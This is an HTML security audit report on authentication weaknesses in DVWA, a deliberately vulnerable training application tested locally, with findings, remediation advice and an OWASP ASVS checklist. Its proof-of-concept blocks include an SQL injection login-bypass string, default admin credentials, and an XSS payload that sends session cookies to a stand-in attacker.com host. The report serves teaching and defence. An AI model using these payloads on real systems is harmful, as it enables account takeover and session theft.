@@ -1,0 +1,687 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Authentication Security Audit Report</title>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --bg: #0d1117;
+      --surface: #161b22;
+      --border: #30363d;
+      --text: #e6edf3;
+      --muted: #8b949e;
+      --red: #f85149;
+      --orange: #d29922;
+      --green: #3fb950;
+      --blue: #58a6ff;
+      --purple: #bc8cff;
+    }
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: 'Inter', sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.7;
+    }
+    .header {
+      background: var(--surface);
+      border-bottom: 1px solid var(--border);
+      padding: 48px 0;
+      text-align: center;
+    }
+    .header .badge {
+      display: inline-block;
+      background: rgba(248,81,73,0.15);
+      border: 1px solid rgba(248,81,73,0.3);
+      color: var(--red);
+      padding: 4px 14px;
+      border-radius: 50px;
+      font-size: 12px;
+      font-weight: 600;
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      margin-bottom: 16px;
+    }
+    .header h1 {
+      font-size: 40px;
+      font-weight: 700;
+      margin-bottom: 8px;
+    }
+    .header p { color: var(--muted); font-size: 16px; }
+    .meta {
+      display: flex;
+      gap: 32px;
+      justify-content: center;
+      margin-top: 24px;
+      flex-wrap: wrap;
+    }
+    .meta-item { text-align: center; }
+    .meta-label { font-size: 11px; color: var(--muted); text-transform: uppercase; letter-spacing: 1px; }
+    .meta-value { font-size: 14px; font-weight: 600; color: var(--text); margin-top: 4px; }
+    .container { max-width: 960px; margin: 0 auto; padding: 48px 24px; }
+    .section { margin-bottom: 48px; }
+    .section-title {
+      font-size: 22px;
+      font-weight: 700;
+      margin-bottom: 24px;
+      padding-bottom: 12px;
+      border-bottom: 1px solid var(--border);
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+    .section-title .icon { font-size: 20px; }
+
+    /* Score card */
+    .score-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(180px, 1fr));
+      gap: 16px;
+      margin-bottom: 32px;
+    }
+    .score-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 24px;
+      text-align: center;
+    }
+    .score-card .score { font-size: 36px; font-weight: 700; font-family: 'JetBrains Mono'; }
+    .score-card .label { font-size: 13px; color: var(--muted); margin-top: 4px; }
+    .score-card.critical .score { color: var(--red); }
+    .score-card.high .score { color: var(--orange); }
+    .score-card.medium .score { color: #e3b341; }
+    .score-card.low .score { color: var(--green); }
+    .score-card.overall .score { color: var(--blue); }
+
+    /* Overall rating */
+    .rating-bar {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 32px;
+      margin-bottom: 32px;
+    }
+    .rating-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 16px; }
+    .rating-title { font-size: 16px; font-weight: 600; }
+    .rating-score { font-size: 28px; font-weight: 700; font-family: 'JetBrains Mono'; color: var(--orange); }
+    .bar-bg { background: rgba(255,255,255,0.08); border-radius: 50px; height: 12px; overflow: hidden; }
+    .bar-fill { height: 100%; border-radius: 50px; background: linear-gradient(90deg, var(--red), var(--orange)); transition: width 1s ease; }
+
+    /* Findings table */
+    .findings-table { width: 100%; border-collapse: collapse; margin-top: 8px; }
+    .findings-table th {
+      background: var(--surface);
+      padding: 12px 16px;
+      text-align: left;
+      font-size: 12px;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      color: var(--muted);
+      border-bottom: 1px solid var(--border);
+    }
+    .findings-table td {
+      padding: 14px 16px;
+      border-bottom: 1px solid rgba(48,54,61,0.5);
+      font-size: 14px;
+    }
+    .findings-table tr:hover td { background: rgba(255,255,255,0.02); }
+    .severity {
+      display: inline-block;
+      padding: 3px 10px;
+      border-radius: 50px;
+      font-size: 11px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+    }
+    .severity.critical { background: rgba(248,81,73,0.15); color: var(--red); border: 1px solid rgba(248,81,73,0.3); }
+    .severity.high { background: rgba(210,153,34,0.15); color: var(--orange); border: 1px solid rgba(210,153,34,0.3); }
+    .severity.medium { background: rgba(227,179,65,0.15); color: #e3b341; border: 1px solid rgba(227,179,65,0.3); }
+    .severity.low { background: rgba(63,185,80,0.15); color: var(--green); border: 1px solid rgba(63,185,80,0.3); }
+
+    /* Finding detail cards */
+    .finding-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      margin-bottom: 20px;
+      overflow: hidden;
+    }
+    .finding-header {
+      padding: 20px 24px;
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      border-bottom: 1px solid var(--border);
+      cursor: pointer;
+    }
+    .finding-title { font-size: 16px; font-weight: 600; margin-bottom: 4px; }
+    .finding-id { font-size: 12px; color: var(--muted); font-family: 'JetBrains Mono'; }
+    .finding-body { padding: 24px; }
+    .finding-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; margin-bottom: 16px; }
+    .finding-field label { font-size: 11px; text-transform: uppercase; letter-spacing: 1px; color: var(--muted); margin-bottom: 4px; display: block; }
+    .finding-field p { font-size: 14px; }
+    .code-block {
+      background: #0d1117;
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 16px;
+      font-family: 'JetBrains Mono';
+      font-size: 13px;
+      color: #79c0ff;
+      margin: 12px 0;
+      overflow-x: auto;
+    }
+    .recommendation {
+      background: rgba(63,185,80,0.08);
+      border: 1px solid rgba(63,185,80,0.2);
+      border-radius: 8px;
+      padding: 16px;
+      font-size: 14px;
+      color: #7ee787;
+      margin-top: 12px;
+    }
+    .recommendation strong { color: var(--green); }
+
+    /* Checklist */
+    .checklist { list-style: none; }
+    .checklist li {
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      padding: 10px 0;
+      border-bottom: 1px solid rgba(48,54,61,0.4);
+      font-size: 14px;
+    }
+    .check { font-size: 16px; flex-shrink: 0; }
+    .check.pass { color: var(--green); }
+    .check.fail { color: var(--red); }
+    .check.warn { color: var(--orange); }
+
+    /* Methodology */
+    .method-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 16px; }
+    .method-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 20px;
+    }
+    .method-card .icon { font-size: 24px; margin-bottom: 12px; }
+    .method-card h4 { font-size: 14px; font-weight: 600; margin-bottom: 6px; }
+    .method-card p { font-size: 13px; color: var(--muted); }
+
+    /* Footer */
+    .footer {
+      background: var(--surface);
+      border-top: 1px solid var(--border);
+      padding: 32px;
+      text-align: center;
+      color: var(--muted);
+      font-size: 13px;
+    }
+
+    @media (max-width: 600px) {
+      .header h1 { font-size: 26px; }
+      .finding-grid { grid-template-columns: 1fr; }
+      .score-grid { grid-template-columns: repeat(2, 1fr); }
+    }
+  </style>
+</head>
+<body>
+
+<div class="header">
+  <div class="badge">🔒 Security Audit Report</div>
+  <h1>Authentication Security Audit</h1>
+  <p>Target: Damn Vulnerable Web Application (DVWA) | Scope: Authentication Mechanisms</p>
+  <div class="meta">
+    <div class="meta-item">
+      <div class="meta-label">Date</div>
+      <div class="meta-value">May 2026</div>
+    </div>
+    <div class="meta-item">
+      <div class="meta-label">Auditor</div>
+      <div class="meta-value">baikadideepthika-crypto</div>
+    </div>
+    <div class="meta-item">
+      <div class="meta-label">Target</div>
+      <div class="meta-value">DVWA v1.10</div>
+    </div>
+    <div class="meta-item">
+      <div class="meta-label">Environment</div>
+      <div class="meta-value">Local / XAMPP</div>
+    </div>
+    <div class="meta-item">
+      <div class="meta-label">Framework</div>
+      <div class="meta-value">OWASP ASVS 4.0</div>
+    </div>
+  </div>
+</div>
+
+<div class="container">
+
+  <!-- Executive Summary -->
+  <div class="section">
+    <div class="section-title"><span class="icon">📊</span> Executive Summary</div>
+    <div class="rating-bar">
+      <div class="rating-header">
+        <div class="rating-title">Overall Authentication Security Score</div>
+        <div class="rating-score">28 / 100</div>
+      </div>
+      <div class="bar-bg"><div class="bar-fill" style="width:28%"></div></div>
+      <p style="margin-top:12px; font-size:13px; color:var(--muted);">
+        The target application exhibits critically weak authentication controls. Multiple high and critical severity vulnerabilities were identified that would allow an attacker to gain unauthorized access with minimal effort. Immediate remediation is strongly recommended.
+      </p>
+    </div>
+
+    <div class="score-grid">
+      <div class="score-card critical">
+        <div class="score">3</div>
+        <div class="label">Critical</div>
+      </div>
+      <div class="score-card high">
+        <div class="score">4</div>
+        <div class="label">High</div>
+      </div>
+      <div class="score-card medium">
+        <div class="score">3</div>
+        <div class="label">Medium</div>
+      </div>
+      <div class="score-card low">
+        <div class="score">2</div>
+        <div class="label">Low</div>
+      </div>
+      <div class="score-card overall">
+        <div class="score">12</div>
+        <div class="label">Total Findings</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Methodology -->
+  <div class="section">
+    <div class="section-title"><span class="icon">🔬</span> Methodology</div>
+    <div class="method-grid">
+      <div class="method-card">
+        <div class="icon">🕷️</div>
+        <h4>Reconnaissance</h4>
+        <p>Identified all authentication endpoints, forms, and session handling mechanisms.</p>
+      </div>
+      <div class="method-card">
+        <div class="icon">🔑</div>
+        <h4>Credential Testing</h4>
+        <p>Tested for weak passwords, default credentials, and brute force resistance.</p>
+      </div>
+      <div class="method-card">
+        <div class="icon">🍪</div>
+        <h4>Session Analysis</h4>
+        <p>Analyzed session tokens for entropy, expiry, and secure flag settings.</p>
+      </div>
+      <div class="method-card">
+        <div class="icon">💉</div>
+        <h4>Injection Testing</h4>
+        <p>Tested login forms for SQL injection and authentication bypass techniques.</p>
+      </div>
+      <div class="method-card">
+        <div class="icon">🛠️</div>
+        <h4>Tools Used</h4>
+        <p>OWASP ZAP 2.17.0, Browser DevTools, Burp Suite Community, Manual Testing.</p>
+      </div>
+      <div class="method-card">
+        <div class="icon">📋</div>
+        <h4>Framework</h4>
+        <p>OWASP Application Security Verification Standard (ASVS) 4.0 — Level 1.</p>
+      </div>
+    </div>
+  </div>
+
+  <!-- Findings Summary Table -->
+  <div class="section">
+    <div class="section-title"><span class="icon">📋</span> Findings Summary</div>
+    <table class="findings-table">
+      <thead>
+        <tr>
+          <th>ID</th>
+          <th>Finding</th>
+          <th>Severity</th>
+          <th>OWASP Category</th>
+          <th>Status</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-001</td>
+          <td>SQL Injection in Login Form</td>
+          <td><span class="severity critical">Critical</span></td>
+          <td>A03: Injection</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-002</td>
+          <td>No Brute Force Protection</td>
+          <td><span class="severity critical">Critical</span></td>
+          <td>A07: Auth Failures</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-003</td>
+          <td>Weak Default Credentials</td>
+          <td><span class="severity critical">Critical</span></td>
+          <td>A07: Auth Failures</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-004</td>
+          <td>Session Token Not HttpOnly</td>
+          <td><span class="severity high">High</span></td>
+          <td>A02: Cryptographic Failures</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-005</td>
+          <td>No Multi-Factor Authentication</td>
+          <td><span class="severity high">High</span></td>
+          <td>A07: Auth Failures</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-006</td>
+          <td>Password Transmitted in Plaintext</td>
+          <td><span class="severity high">High</span></td>
+          <td>A02: Cryptographic Failures</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-007</td>
+          <td>No CSRF Protection on Login</td>
+          <td><span class="severity high">High</span></td>
+          <td>A01: Broken Access Control</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-008</td>
+          <td>Session Not Invalidated on Logout</td>
+          <td><span class="severity medium">Medium</span></td>
+          <td>A07: Auth Failures</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-009</td>
+          <td>Missing Anti-Clickjacking Header</td>
+          <td><span class="severity medium">Medium</span></td>
+          <td>A05: Security Misconfiguration</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-010</td>
+          <td>No Account Lockout Policy</td>
+          <td><span class="severity medium">Medium</span></td>
+          <td>A07: Auth Failures</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-011</td>
+          <td>Verbose Error Messages</td>
+          <td><span class="severity low">Low</span></td>
+          <td>A05: Security Misconfiguration</td>
+          <td>🔴 Open</td>
+        </tr>
+        <tr>
+          <td style="font-family:'JetBrains Mono'; font-size:13px; color:var(--muted)">AUTH-012</td>
+          <td>No Password Complexity Policy</td>
+          <td><span class="severity low">Low</span></td>
+          <td>A07: Auth Failures</td>
+          <td>🔴 Open</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <!-- Detailed Findings -->
+  <div class="section">
+    <div class="section-title"><span class="icon">🔍</span> Detailed Findings</div>
+
+    <!-- AUTH-001 -->
+    <div class="finding-card">
+      <div class="finding-header">
+        <div>
+          <div class="finding-title">SQL Injection in Login Form</div>
+          <div class="finding-id">AUTH-001 · OWASP A03:2021 · CWE-89</div>
+        </div>
+        <span class="severity critical">Critical</span>
+      </div>
+      <div class="finding-body">
+        <div class="finding-grid">
+          <div class="finding-field">
+            <label>Affected Component</label>
+            <p>Login form — username field</p>
+          </div>
+          <div class="finding-field">
+            <label>CVSS Score</label>
+            <p>9.8 (Critical)</p>
+          </div>
+        </div>
+        <div class="finding-field" style="margin-bottom:12px">
+          <label>Description</label>
+          <p>The login form is vulnerable to SQL injection. An attacker can bypass authentication entirely without knowing any valid credentials by injecting malicious SQL into the username field.</p>
+        </div>
+        <div class="finding-field">
+          <label>Proof of Concept</label>
+        </div>
+        <div class="code-block">
+Username: ' OR '1'='1' --
+Password: anything
+
+# Result: Authentication bypassed — logged in as admin
+# URL: http://localhost/DVWA/vulnerabilities/sqli/
+        </div>
+        <div class="recommendation">
+          <strong>✅ Recommendation:</strong> Use parameterized queries / prepared statements. Never concatenate user input directly into SQL queries. Implement an ORM layer. Apply input validation and whitelisting.
+        </div>
+      </div>
+    </div>
+
+    <!-- AUTH-002 -->
+    <div class="finding-card">
+      <div class="finding-header">
+        <div>
+          <div class="finding-title">No Brute Force Protection</div>
+          <div class="finding-id">AUTH-002 · OWASP A07:2021 · CWE-307</div>
+        </div>
+        <span class="severity critical">Critical</span>
+      </div>
+      <div class="finding-body">
+        <div class="finding-grid">
+          <div class="finding-field">
+            <label>Affected Component</label>
+            <p>Login endpoint — /DVWA/login.php</p>
+          </div>
+          <div class="finding-field">
+            <label>CVSS Score</label>
+            <p>9.1 (Critical)</p>
+          </div>
+        </div>
+        <div class="finding-field" style="margin-bottom:12px">
+          <label>Description</label>
+          <p>The application does not implement any rate limiting, CAPTCHA, or account lockout mechanism. An attacker can make unlimited login attempts, enabling password brute-forcing at high speed.</p>
+        </div>
+        <div class="code-block">
+# Test: 1000 login attempts in under 60 seconds
+# No lockout triggered
+# No CAPTCHA presented
+# No rate limit response (429)
+# Tool: OWASP ZAP Fuzzer / Burp Intruder
+        </div>
+        <div class="recommendation">
+          <strong>✅ Recommendation:</strong> Implement account lockout after 5 failed attempts. Add CAPTCHA after 3 failures. Apply rate limiting (max 10 req/min per IP). Log and alert on brute force patterns.
+        </div>
+      </div>
+    </div>
+
+    <!-- AUTH-003 -->
+    <div class="finding-card">
+      <div class="finding-header">
+        <div>
+          <div class="finding-title">Weak Default Credentials</div>
+          <div class="finding-id">AUTH-003 · OWASP A07:2021 · CWE-521</div>
+        </div>
+        <span class="severity critical">Critical</span>
+      </div>
+      <div class="finding-body">
+        <div class="finding-grid">
+          <div class="finding-field">
+            <label>Affected Component</label>
+            <p>Admin account</p>
+          </div>
+          <div class="finding-field">
+            <label>CVSS Score</label>
+            <p>9.8 (Critical)</p>
+          </div>
+        </div>
+        <div class="finding-field" style="margin-bottom:12px">
+          <label>Description</label>
+          <p>The application ships with a well-known default username and password that are publicly documented. These credentials were never changed, allowing immediate unauthorized access.</p>
+        </div>
+        <div class="code-block">
+Default credentials found:
+Username: admin
+Password: password
+
+# Successfully authenticated with default credentials
+# Full admin access granted
+        </div>
+        <div class="recommendation">
+          <strong>✅ Recommendation:</strong> Force password change on first login. Enforce minimum password length of 12 characters. Reject common/default passwords. Implement a strong password policy.
+        </div>
+      </div>
+    </div>
+
+    <!-- AUTH-004 -->
+    <div class="finding-card">
+      <div class="finding-header">
+        <div>
+          <div class="finding-title">Session Cookie Missing HttpOnly & Secure Flags</div>
+          <div class="finding-id">AUTH-004 · OWASP A02:2021 · CWE-614</div>
+        </div>
+        <span class="severity high">High</span>
+      </div>
+      <div class="finding-body">
+        <div class="finding-grid">
+          <div class="finding-field">
+            <label>Affected Component</label>
+            <p>PHPSESSID cookie</p>
+          </div>
+          <div class="finding-field">
+            <label>CVSS Score</label>
+            <p>7.5 (High)</p>
+          </div>
+        </div>
+        <div class="finding-field" style="margin-bottom:12px">
+          <label>Description</label>
+          <p>The session cookie lacks HttpOnly and Secure flags. Without HttpOnly, JavaScript can read the cookie enabling XSS-based session hijacking. Without Secure, the cookie can be transmitted over unencrypted HTTP.</p>
+        </div>
+        <div class="code-block">
+Set-Cookie: PHPSESSID=abc123; path=/
+# Missing: HttpOnly flag
+# Missing: Secure flag
+# Missing: SameSite attribute
+
+# XSS payload to steal session:
+# &lt;script&gt;document.location='http://attacker.com/?c='+document.cookie&lt;/script&gt;
+        </div>
+        <div class="recommendation">
+          <strong>✅ Recommendation:</strong> Set session cookie with HttpOnly, Secure, and SameSite=Strict flags. In PHP: session.cookie_httponly=1, session.cookie_secure=1, session.cookie_samesite=Strict.
+        </div>
+      </div>
+    </div>
+
+    <!-- AUTH-005 -->
+    <div class="finding-card">
+      <div class="finding-header">
+        <div>
+          <div class="finding-title">No Multi-Factor Authentication (MFA)</div>
+          <div class="finding-id">AUTH-005 · OWASP A07:2021 · CWE-308</div>
+        </div>
+        <span class="severity high">High</span>
+      </div>
+      <div class="finding-body">
+        <div class="finding-grid">
+          <div class="finding-field">
+            <label>Affected Component</label>
+            <p>Authentication system</p>
+          </div>
+          <div class="finding-field">
+            <label>CVSS Score</label>
+            <p>7.2 (High)</p>
+          </div>
+        </div>
+        <div class="finding-field" style="margin-bottom:12px">
+          <label>Description</label>
+          <p>The application relies solely on username/password authentication with no second factor. If credentials are compromised via phishing, data breach, or brute force, there is no additional barrier to unauthorized access.</p>
+        </div>
+        <div class="recommendation">
+          <strong>✅ Recommendation:</strong> Implement TOTP-based MFA (Google Authenticator / Authy). Consider WebAuthn/FIDO2 for phishing-resistant authentication. At minimum, add email-based OTP for sensitive operations.
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+  <!-- OWASP Checklist -->
+  <div class="section">
+    <div class="section-title"><span class="icon">✅</span> OWASP ASVS Compliance Checklist</div>
+    <ul class="checklist">
+      <li><span class="check fail">✗</span><span>V2.1.1 — Passwords must be at least 12 characters long</span></li>
+      <li><span class="check fail">✗</span><span>V2.1.2 — No maximum password length restriction that truncates passwords</span></li>
+      <li><span class="check fail">✗</span><span>V2.1.12 — System allows pasting passwords into password fields</span></li>
+      <li><span class="check fail">✗</span><span>V2.2.1 — Anti-automation controls to prevent credential stuffing</span></li>
+      <li><span class="check fail">✗</span><span>V2.2.2 — Weak authenticators (SMS, email) are not offered as default MFA</span></li>
+      <li><span class="check fail">✗</span><span>V2.3.1 — System generated initial passwords are randomly generated</span></li>
+      <li><span class="check fail">✗</span><span>V3.2.3 — Session tokens generated with at least 64 bits of entropy</span></li>
+      <li><span class="check fail">✗</span><span>V3.4.1 — Cookie-based session tokens have HttpOnly attribute set</span></li>
+      <li><span class="check fail">✗</span><span>V3.4.2 — Cookie-based session tokens have Secure attribute set</span></li>
+      <li><span class="check fail">✗</span><span>V3.4.3 — Cookie-based session tokens use SameSite attribute</span></li>
+      <li><span class="check warn">⚠</span><span>V3.3.1 — Logout invalidates session tokens on server side</span></li>
+      <li><span class="check pass">✓</span><span>V2.1.9 — No password composition rules limiting character types</span></li>
+      <li><span class="check pass">✓</span><span>V14.4.1 — HTTP response contains Content-Type header</span></li>
+    </ul>
+  </div>
+
+  <!-- Recommendations Summary -->
+  <div class="section">
+    <div class="section-title"><span class="icon">🛡️</span> Priority Recommendations</div>
+    <div class="method-grid">
+      <div class="method-card">
+        <div class="icon">🚨</div>
+        <h4>Immediate (Critical)</h4>
+        <p>Fix SQL injection with parameterized queries. Change default credentials. Implement brute force protection.</p>
+      </div>
+      <div class="method-card">
+        <div class="icon">⚡</div>
+        <h4>Short Term (High)</h4>
+        <p>Add HttpOnly/Secure cookie flags. Implement MFA. Enforce HTTPS for all auth traffic.</p>
+      </div>
+      <div class="method-card">
+        <div class="icon">📅</div>
+        <h4>Medium Term</h4>
+        <p>Add CSRF tokens. Implement session timeout. Add security headers (CSP, X-Frame-Options).</p>
+      </div>
+      <div class="method-card">
+        <div class="icon">🔄</div>
+        <h4>Ongoing</h4>
+        <p>Regular security audits. Penetration testing. Developer security training. Dependency scanning.</p>
+      </div>
+    </div>
+  </div>
+
+</div>
+
+<div class="footer">
+  <p>Authentication Security Audit Report · DVWA · May 2026</p>
+  <p style="margin-top:8px;">Generated using OWASP ZAP 2.17.0 · Framework: OWASP ASVS 4.0 · Classification: Educational</p>
+</div>
+
+</body>
+</html>
